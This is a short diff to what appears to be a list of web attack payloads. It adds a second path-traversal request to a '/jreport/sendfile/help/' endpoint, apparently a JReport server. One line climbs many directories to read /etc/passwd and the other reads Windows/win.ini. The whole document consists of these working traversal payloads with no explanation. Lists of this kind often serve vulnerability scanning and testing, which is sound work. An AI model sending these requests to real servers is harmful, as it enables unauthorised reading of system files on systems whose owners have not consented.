@@ -1,1 +1,3 @@
 /jreport/sendfile/help/../../../../../../../../../../../../../../etc/passwd
+
+/jreport/sendfile/help/../../../../../../../../../../../../../../Windows/win.ini
